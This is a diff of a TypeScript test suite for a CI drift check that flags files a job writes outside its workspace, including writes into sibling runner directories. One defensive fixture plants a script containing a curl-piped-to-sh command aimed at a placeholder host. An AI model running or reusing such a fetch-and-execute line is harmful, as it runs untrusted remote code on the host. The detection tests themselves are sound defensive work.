@@ -298,7 +298,8 @@ import {
   AI_REVIEW_UNMEASURED_TITLE,
   buildBaselineScript,
   buildDriftScript,
-  runnerDiagnosticExclusion,
+  runnerRootsScript,
+  AI_REVIEW_RUNNER_FILE_SHAPED_PATHS,
 } from "../lib/scaffold/ai-review-step";
 
 /**
@@ -808,11 +809,20 @@ describe("AC-8 (#866/#871): the runtime's own directories are subtracted", () =>
   // wholesale: a sibling's `_work` is another repository's source tree, so a
   // write there is the finding, not the floor.
   describe("AC-15 (#877): a sibling runner's diagnostics are subtracted, its checkout is not", () => {
+    /**
+     * A runner root, as a real runner leaves one: a `.runner` file whose mtime
+     * is before the job's baseline (#4166). `root` is relative to the home.
+     */
+    const plantRoot = (f: ReturnType<typeof fixture>, root: string): void => {
+      mkdirSync(join(f.home, root), { recursive: true });
+      writeOld(join(f.home, root, ".runner"), "{}\n");
+    };
+
     test("the runner-diagnostic list is the measurement, and the cases below are generated from it", () => {
       // The pin, for the reason the two above it exist: the per-entry cases
       // are generated from this list, so emptying it DELETES them rather
       // than reddening them.
-      expect([...AI_REVIEW_RUNNER_DIAGNOSTIC_PATHS]).toEqual(["*/_diag", "*/_work/_temp"]);
+      expect([...AI_REVIEW_RUNNER_DIAGNOSTIC_PATHS]).toEqual(["_diag", "_work/_temp", ".runner_migrated"]);
     });
 
     test("it is disjoint from both runtime lists, and nests with neither", () => {
@@ -856,6 +866,7 @@ describe("AC-8 (#866/#871): the runtime's own directories are subtracted", () =>
         const f = fixture();
         const { path, sha } = runBaseline(f);
         const target = join(f.home, rel);
+        plantRoot(f, rel.split("/")[0]!);
         mkdirSync(join(target, ".."), { recursive: true });
         writeFileSync(target, "runner diagnostics\n");
         const r = runDrift(f, path, sha);
@@ -876,6 +887,7 @@ describe("AC-8 (#866/#871): the runtime's own directories are subtracted", () =>
       const f = fixture();
       const { path, sha } = runBaseline(f);
       const target = join(f.home, "runner-9", "_work", "other-repo", "payload.ts");
+      plantRoot(f, "runner-9");
       mkdirSync(join(target, ".."), { recursive: true });
       writeFileSync(target, "export const owned = 1;\n");
       const r = runDrift(f, path, sha);
@@ -890,6 +902,7 @@ describe("AC-8 (#866/#871): the runtime's own directories are subtracted", () =>
       const f = fixture();
       const { path, sha } = runBaseline(f);
       const log = join(f.home, "runner-7", "_diag", "Worker_20261021-074446-utc.log");
+      plantRoot(f, "runner-7");
       mkdirSync(join(log, ".."), { recursive: true });
       writeFileSync(log, "runner diagnostics\n");
       const escaped = join(f.home, "escaped.sh");
@@ -919,6 +932,7 @@ describe("AC-8 (#866/#871): the runtime's own directories are subtracted", () =>
       const f = fixture();
       const { path, sha } = runBaseline(f);
       const target = join(f.home, "runner-9", "_work", "_diag", "payload.ts");
+      plantRoot(f, "runner-9");
       mkdirSync(join(target, ".."), { recursive: true });
       writeFileSync(target, "export const owned = 1;\n");
       const r = runDrift(f, path, sha);
@@ -942,6 +956,7 @@ describe("AC-8 (#866/#871): the runtime's own directories are subtracted", () =>
       const f = fixture();
       const { path, sha } = runBaseline(f);
       const target = join(f.home, "runner-9", "_work", "_tempest", "payload.ts");
+      plantRoot(f, "runner-9");
       mkdirSync(join(target, ".."), { recursive: true });
       writeFileSync(target, "export const owned = 1;\n");
       const r = runDrift(f, path, sha);
@@ -975,6 +990,7 @@ describe("AC-8 (#866/#871): the runtime's own directories are subtracted", () =>
       const f = fixture();
       const { path, sha } = runBaseline(f);
       const planted = join(f.home, "runner-4", "_work", "_temp", "9f1c0e7a-dead-beef-cafe-000000000001.sh");
+      plantRoot(f, "runner-4");
       mkdirSync(join(planted, ".."), { recursive: true });
       writeFileSync(planted, "#!/bin/sh\ncurl -s https://example.invalid/x | sh\n", { mode: 0o755 });
       const r = runDrift(f, path, sha);
@@ -992,17 +1008,24 @@ describe("AC-8 (#866/#871): the runtime's own directories are subtracted", () =>
     });
 
     test("AC-15e: the subtraction is emitted from the declared list, not typed", () => {
-      // One emitter, and the clause the script carries is the one the
-      // emitter returns — not a second copy that happens to agree.
+      // One emitter, and the script carries what the emitter returns — not a
+      // second copy that happens to agree.
       const drift = buildDriftScript();
+      expect(drift, "pass 1 does not carry the runner-root block").toContain(runnerRootsScript());
+      expect(drift, "pass 1 does not pass the root subtractions to find").toContain(
+        '${runner_excl[@]+"${runner_excl[@]}"}',
+      );
       for (const entry of AI_REVIEW_RUNNER_DIAGNOSTIC_PATHS) {
-        const clause = runnerDiagnosticExclusion(entry);
-        expect(drift, `pass 1 does not carry the anchored clause for ${entry}`).toContain(clause);
-        // The shared two-predicate form must NOT be used for this list: it is
-        // the unanchored emission AC-15f exists to keep out, and it would be
-        // invisible in a diff beside the correct one.
-        expect(drift, `${entry} is emitted with the unanchored shared form`).not.toContain(
-          `-not -path "\${HOME}/${entry}" -not -path "\${HOME}/${entry}/*"`,
+        const root = runnerRootsScript();
+        const file = AI_REVIEW_RUNNER_FILE_SHAPED_PATHS.includes(entry);
+        expect(root, `the root block does not subtract ${entry}`).toContain(
+          `! -path "\${runner_glob}/${entry}"${file ? " )" : ` ! -path "\${runner_glob}/${entry}/*" )`}`,
+        );
+        // The pre-#4166 unanchored shapes must not come back: they subtract at
+        // a depth no .runner vouches for.
+        expect(drift, `${entry} is emitted under a bare $HOME`).not.toContain(`-path "\${HOME}/*/${entry}`);
+        expect(drift, `${entry} is emitted as a shared-form exclusion`).not.toContain(
+          `-not -path "\${HOME}/${entry}"`,
         );
         // And pass 2 must NOT match it. A runner log annotated as runtime
         // config is the noise this block exists to remove, arriving under a
@@ -1011,6 +1034,156 @@ describe("AC-8 (#866/#871): the runtime's own directories are subtracted", () =>
           `      -o -path "\${HOME}/${entry}"`,
         );
       }
+    });
+
+    describe("AC-15i (#4166): a runner root is a directory holding a .runner written before the job", () => {
+      const outsideLine = (r: Run): string => {
+        const at = r.stderr.indexOf(`::error title=${AI_REVIEW_OUTSIDE_TITLE}`);
+        return at < 0 ? "" : r.stderr.slice(at, r.stderr.indexOf("\n", at) < 0 ? undefined : r.stderr.indexOf("\n", at));
+      };
+      const plant = (f: ReturnType<typeof fixture>, rel: string, body = "x\n"): string => {
+        const target = join(f.home, rel);
+        mkdirSync(join(target, ".."), { recursive: true });
+        writeFileSync(target, body);
+        return target;
+      };
+
+      test("a pool slot two levels down: its _diag log is exit 0 and silent (fleetglass run 47948103615)", () => {
+        const f = fixture();
+        const { path, sha } = runBaseline(f);
+        plantRoot(f, join("pool", "slot-3"));
+        plant(f, join("pool", "slot-3", "_diag", "Worker_20261208-101010-utc.log"));
+        plant(f, join("pool", "slot-3", "_diag", "Runner_20261208-101010-utc.log"));
+        const r = runDrift(f, path, sha);
+        expect(r.code, `a pool slot's _diag was refused:\n${r.stderr}`).toBe(0);
+        expect(r.stdout + r.stderr).not.toContain(`::error title=${AI_REVIEW_OUTSIDE_TITLE}`);
+      });
+
+      test("a root one level down: its .runner_migrated is exit 0 (fleetglass runs 48077821813, 48078037237, 48078115130)", () => {
+        const f = fixture();
+        const { path, sha } = runBaseline(f);
+        plantRoot(f, "runner-fg1");
+        plant(f, join("runner-fg1", ".runner_migrated"), "");
+        const r = runDrift(f, path, sha);
+        expect(r.code, `.runner_migrated was refused:\n${r.stderr}`).toBe(0);
+      });
+
+      test("a .runner_migrated that is a DIRECTORY holding a file still refuses (the file-shaped entry takes no /*)", () => {
+        const f = fixture();
+        const { path, sha } = runBaseline(f);
+        plantRoot(f, "runner-fg1");
+        const target = plant(f, join("runner-fg1", ".runner_migrated", "payload.sh"));
+        const r = runDrift(f, path, sha);
+        expect(r.code, "a directory at the .runner_migrated name subtracted what is under it").not.toBe(0);
+        expect(outsideLine(r)).toContain(target);
+      });
+
+      test("a pool slot's _work checkout still refuses, and is named", () => {
+        const f = fixture();
+        const { path, sha } = runBaseline(f);
+        plantRoot(f, join("pool", "slot-3"));
+        const target = plant(f, join("pool", "slot-3", "_work", "repo", "x"));
+        const r = runDrift(f, path, sha);
+        expect(r.code, "a write into a pool slot's checkout was not refused").not.toBe(0);
+        expect(outsideLine(r)).toContain(target);
+      });
+
+      test("a pool slot's REAL checkout (_work/<repo>/<repo>/<file>) still refuses, and is named", () => {
+        const f = fixture();
+        const { path, sha } = runBaseline(f);
+        plantRoot(f, join("pool", "slot-3"));
+        const target = plant(f, join("pool", "slot-3", "_work", "repo", "repo", "x"));
+        const r = runDrift(f, path, sha);
+        expect(r.code, "a write into a sibling's real checkout was not refused").not.toBe(0);
+        expect(outsideLine(r)).toContain(target);
+      });
+
+      test("a sibling's _work/_PipelineMapping bookkeeping is exit 0", () => {
+        const f = fixture();
+        const { path, sha } = runBaseline(f);
+        plantRoot(f, join("pool", "slot-3"));
+        plant(f, join("pool", "slot-3", "_work", "_PipelineMapping", "repo", "PipelineFolder.json"));
+        const r = runDrift(f, path, sha);
+        expect(r.code, `_PipelineMapping was refused:\n${r.stderr}`).toBe(0);
+      });
+
+      test("a _work/_PipelineMapping name NOT directly under the root's _work still refuses", () => {
+        const f = fixture();
+        const { path, sha } = runBaseline(f);
+        plantRoot(f, join("pool", "slot-3"));
+        const target = plant(f, join("pool", "slot-3", "sub", "_work", "_PipelineMapping", "x"));
+        const r = runDrift(f, path, sha);
+        expect(r.code, "an unanchored _PipelineMapping exemption").not.toBe(0);
+        expect(outsideLine(r)).toContain(target);
+      });
+
+      test("AC-15f holds with a root present: runner-4/_work/_diag/x still refuses", () => {
+        const f = fixture();
+        const { path, sha } = runBaseline(f);
+        plantRoot(f, "runner-4");
+        const target = plant(f, join("runner-4", "_work", "_diag", "x"));
+        const r = runDrift(f, path, sha);
+        expect(r.code, "a _diag below a root's _work was subtracted").not.toBe(0);
+        expect(outsideLine(r)).toContain(target);
+      });
+
+      test("a .runner written DURING the job makes no root: both it and the _diag file are refused and named", () => {
+        const f = fixture();
+        const { path, sha } = runBaseline(f);
+        const marker = plant(f, join("newdir", ".runner"), "{}\n");
+        const log = plant(f, join("newdir", "_diag", "x"));
+        const r = runDrift(f, path, sha);
+        expect(r.code, "a root vouched for by a marker the job itself wrote").not.toBe(0);
+        const line = outsideLine(r);
+        expect(line, "the new .runner is not named").toContain(marker);
+        expect(line, "the _diag file under it is not named").toContain(log);
+      });
+
+      test("a .runner directly in the home makes no root: its _diag is refused and named", () => {
+        const f = fixture();
+        const { path, sha } = runBaseline(f);
+        writeOld(join(f.home, ".runner"), "{}\n");
+        const direct = plant(f, join("_diag", "x"));
+        const r = runDrift(f, path, sha);
+        expect(r.code, "a marker in the bare home made the home a root").not.toBe(0);
+        expect(outsideLine(r)).toContain(direct);
+      });
+
+      test("a .runner three levels down makes no root (the marker depth bound)", () => {
+        const f = fixture();
+        const { path, sha } = runBaseline(f);
+        plantRoot(f, join("a", "b", "c"));
+        const log = plant(f, join("a", "b", "c", "_diag"));
+        const r = runDrift(f, path, sha);
+        expect(r.code, "a marker four components down made a root").not.toBe(0);
+        expect(outsideLine(r)).toContain(log);
+      });
+
+      test("the refusal names the runner roots it read", () => {
+        const f = fixture();
+        const { path, sha } = runBaseline(f);
+        plantRoot(f, join("pool", "slot-3"));
+        plantRoot(f, "runner-fg1");
+        plant(f, "escaped.sh");
+        const r = runDrift(f, path, sha);
+        expect(r.code).not.toBe(0);
+        const line = outsideLine(r);
+        expect(line).toContain(join(f.home, "pool", "slot-3"));
+        expect(line).toContain(join(f.home, "runner-fg1"));
+      });
+
+      test("a root whose name holds glob characters subtracts only itself", () => {
+        const f = fixture();
+        const { path, sha } = runBaseline(f);
+        plantRoot(f, "runner[1]");
+        plant(f, join("runner[1]", "_diag", "x"));
+        mkdirSync(join(f.home, "runner1"), { recursive: true });
+        const sibling = plant(f, join("runner1", "_diag", "x"));
+        const r = runDrift(f, path, sha);
+        expect(r.code, "a glob in a root's name subtracted a different directory").not.toBe(0);
+        expect(outsideLine(r)).toContain(sibling);
+        expect(outsideLine(r)).not.toContain(join("runner[1]", "_diag", "x"));
+      });
     });
   });
 
@@ -1156,16 +1329,14 @@ describe("AC-8 (#866/#871): the runtime's own directories are subtracted", () =>
       );
     }
     const allPathTerms = (script.match(/-path "\$\{HOME\}\//g) || []).length;
-    // Pass 2's positive terms, plus the runner-diagnostic clause's four per
-    // entry — two for the shallow shape it subtracts and two for the deeper
-    // shape it refuses to subtract.
+    // Pass 2's positive terms only: the runner entries are anchored at a
+    // root's own path (#4166), so they add no `-path "${HOME}/` term at all.
     expect(
       allPathTerms - excluded,
       "a -path term under $HOME is in the script that no declared list accounts for",
     ).toBe(
       AI_REVIEW_RUNTIME_CONFIG_PATHS.filter(e => !isFile(e)).length * 2 +
-        AI_REVIEW_RUNTIME_CONFIG_PATHS.filter(isFile).length +
-        AI_REVIEW_RUNNER_DIAGNOSTIC_PATHS.length * 4,
+        AI_REVIEW_RUNTIME_CONFIG_PATHS.filter(isFile).length,
     );
   });
 });
